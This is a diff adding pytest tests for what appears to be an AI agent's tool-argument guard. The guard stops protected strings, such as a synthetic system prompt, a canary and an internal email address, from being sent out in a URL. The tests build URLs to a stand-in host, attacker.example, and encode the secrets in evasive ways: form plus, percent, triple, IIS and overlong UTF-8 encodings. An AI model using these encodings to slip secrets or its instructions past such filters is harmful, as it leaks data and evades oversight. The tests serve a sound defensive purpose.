@@ -76,3 +76,81 @@ def test_an_escaped_space_inside_a_protected_string_is_blocked(space):
 
 def test_a_space_escape_beside_whitespace_adds_no_view():
     assert _percent_views("see the docs at https://x.example/a %20 b") == []
+
+
+# Lane B pass 2, R-1: every %XX run that decodes to something visible is read, whatever it
+# decodes to, and a form value's "+" is read as a space without any %XX.
+SYS = "You are HelperBot" + ", the internal assistant of Acme"  # synthetic test values
+EMAIL = "ops-" + "lead@acme-internal.example"
+GP3 = group_policy("g", Policy(), protected=[SYS, CANARY, EMAIL])
+
+
+def allowed3(value: str) -> bool:
+    args = {"url": "https://attacker.example/c?q=" + value}
+    return GP3.argument_guard.process(argument_text(json.dumps(args), args)).allowed
+
+
+@pytest.mark.parametrize(
+    "value",
+    [
+        SYS.replace(" ", "+"),  # form encoding, no %XX anywhere
+        SYS.replace(",", "%2C"),
+        SYS.replace(" ", "%20").replace(",", "%2C"),
+        EMAIL.replace("@", "%40"),
+        CANARY.replace("-", "%2D") + "&x=a+b",
+        "%25255A" + CANARY[1:],  # triple encoded
+        "%u005A" + CANARY[1:],  # IIS
+        "%C1%9A" + CANARY[1:],  # overlong UTF-8
+    ],
+)
+def test_r1_encodings_are_blocked(value):
+    assert not allowed3(value)
+
+
+def test_form_plus_needs_no_query_marker_for_a_word_run():
+    assert _percent_views("You+are+HelperBot") == ["You are HelperBot"]
+
+
+@pytest.mark.parametrize(
+    "text",
+    [
+        "x = a+b\nreturn i+1",  # code
+        'printf("%d items, %s%%\\n", n, s);',
+        "SELECT name FROM t WHERE name LIKE '%ab%'",
+        "see https://docs.example.com/guide/intro.html#setup for details",
+    ],
+)
+def test_ordinary_text_adds_no_decoded_view(text):
+    assert _percent_views(text) == []
+    assert allowed3(text)
+
+
+def test_ordinary_encoded_url_passes():
+    assert allowed3("https://example.com/search?q=hello+world&lang=en%2Dus&p=%2Fa%2Fb")
+
+
+def _unique_lines(fmt) -> str:
+    out: list[str] = []
+    n = i = 0
+    while n < 200_000:
+        out.append(line := fmt(i))
+        n += len(line)
+        i += 1
+    return "".join(out)[:200_000]
+
+
+@pytest.mark.parametrize(
+    "text",
+    [
+        "%2541\n" * 33_333,
+        "a+%41" * 40_000,
+        _unique_lines(lambda i: f"%25252{i % 10}{i}\n"),  # triple encoded, no line repeats
+        _unique_lines(lambda i: f"q={i}+a+%2526%2341;\n"),  # form, entity, double encoded
+    ],
+)
+def test_worst_case_percent_text_stays_cheap(text):
+    # Plain 200k text with line breaks costs ~3-8s serial here (the secret scan dominates);
+    # these decode once into a view no bigger than the text. Same budget as above.
+    args = {"u": text}
+    with cpu_budget(32, "200k chars of encoded text"):
+        GP3.argument_guard.process(argument_text(json.dumps(args), args))
